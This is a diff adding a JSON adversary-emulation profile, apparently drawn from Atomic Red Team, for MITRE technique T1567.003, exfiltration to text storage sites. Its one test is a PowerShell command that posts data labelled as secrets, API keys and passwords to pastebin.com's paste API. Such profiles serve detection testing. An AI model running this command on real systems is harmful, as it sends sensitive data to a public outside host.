@@ -1,0 +1,23 @@
+{
+  "profile_id": "profile_t1567_003",
+  "name": "T1567.003: Exfiltration Over Web Service: Exfiltration to Text Storage Sites",
+  "tactical_phase": "Exfiltration",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1567.003.",
+  "technique_ids": [
+    "T1567.003"
+  ],
+  "chain_sequence": [
+    1
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1567.003",
+      "technique_name": "Exfiltration Over Web Service: Exfiltration to Text Storage Sites",
+      "name": "Exfiltrate data with HTTP POST to text storage sites - pastebin.com (Windows)",
+      "auto_generated_guid": "c2e8ab6e-431e-460a-a2aa-3bc6a32022e3",
+      "executor": "powershell",
+      "command": "$apiKey = \"#{api_key}\"\n$content = \"secrets, api keys, passwords...\"\n$url = \"https://pastebin.com/api/api_post.php\"\n$postData = @{\n  api_dev_key   = $apiKey\n  api_option    = \"paste\"\n  api_paste_code = $content\n}\n$response = Invoke-RestMethod -Uri $url -Method Post -Body $postData\nWrite-Host \"Your paste URL: $response\"\n"
+    }
+  ]
+}
